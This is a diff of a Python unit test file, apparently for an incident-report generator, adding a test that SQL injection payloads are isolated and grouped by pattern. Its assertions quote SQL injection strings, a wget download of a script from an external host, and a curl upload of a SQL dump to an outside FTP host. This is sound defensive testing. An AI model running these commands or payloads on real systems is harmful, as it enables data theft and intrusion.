@@ -134,7 +134,7 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn("UNION SELECT password FROM users", text)
                 self.assertIn(f"wget http://{EXT}/x.sh", text)
                 for i in range(25):
-                    self.assertIn(f"/p?id={i}' AND SLEEP(5)--", text)
+                    self.assertIn(f"{i}' AND SLEEP(5)--", text)
                 self.assertIn("ET WEB_SERVER SQL Injection Attempt", text)
 
     def test_credentials_and_keys_masked(self):
@@ -169,6 +169,16 @@ class IncidentReportTest(unittest.TestCase):
                 self.assertIn(f"curl -T /tmp/a.sql ftp://{EXT}/", steps)
                 self.assertNotIn("NOISEMARK", steps)
                 self.assertNotIn("Events (", steps)
+
+    def test_payloads_isolated_and_grouped_by_pattern(self):
+        # owner, 2026-12-10: isolate the payloads first, not the raw event, so the pattern shows without reading
+        for name, text in self.both():
+            with self.subTest(name):
+                steps = text[text.find("Steps"):text.find("Indicators")]
+                self.assertNotIn("HTTP/1.1", steps)                     # the parameter's value, not the request
+                self.assertRegex(steps, r"25x\W+N' AND SLEEP\(N\)--")   # 25 payloads, one pattern
+                self.assertRegex(steps, r"in parameter id of /p,")
+                self.assertIn("1' UNION SELECT password FROM users--", steps)
 
     def test_whole_events_in_a_folded_appendix(self):
         tail = self.html[self.html.find("Scope and limits"):]
